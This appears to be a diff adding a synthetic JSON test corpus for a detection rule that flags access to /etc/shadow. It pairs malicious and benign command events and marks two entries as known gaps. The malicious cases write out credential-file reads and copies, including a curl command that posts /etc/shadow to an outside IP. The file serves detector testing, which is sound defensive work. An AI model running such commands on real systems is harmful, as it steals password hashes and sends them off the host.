@@ -1,0 +1,314 @@
+{
+ "rule": "SX-024",
+ "description": "Synthetic labeled cases. A regression corpus, not a real-world evaluation.",
+ "cases": [
+  {
+   "id": "SX-024-m01",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "cat",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cat",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m02",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "sudo in a script",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "sudo cat /etc/shadow | head"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m03",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "copy away",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cp",
+      "/etc/shadow",
+      "/tmp/s"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m04",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "grep root hash",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "grep",
+      "root",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m05",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "archive",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "tar",
+      "czf",
+      "/tmp/a.tgz",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m06",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "dd",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "dd",
+      "if=/etc/shadow",
+      "of=/tmp/s"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m07",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "post with curl",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "-d",
+      "@/etc/shadow",
+      "http://198.51.100.7/"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-m08",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "redirect input",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "base64 < /etc/shadow"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-g01",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "relative path",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cat",
+      "shadow"
+     ],
+     "user": "alice"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-024-g02",
+   "rule": "SX-024",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "archive of the whole directory",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "tar",
+      "czf",
+      "/tmp/etc.tgz",
+      "/etc"
+     ],
+     "user": "alice"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-024-b01",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "stat",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "stat",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-b02",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "fix permissions",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "chmod",
+      "640",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-b03",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "list",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "ls",
+      "-l",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-b04",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "search for the path text",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "grep",
+      "/etc/shadow",
+      "/srv/policy.md"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-b05",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "restore from backup",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cp",
+      "/srv/backup/shadow",
+      "/etc/shadow"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-b06",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "read passwd",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cat",
+      "/etc/passwd"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-024-b07",
+   "rule": "SX-024",
+   "label": "benign",
+   "synthetic": true,
+   "note": "similar name",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "cat",
+      "/etc/shadow-notes.txt"
+     ],
+     "user": "alice"
+    }
+   ]
+  }
+ ]
+}
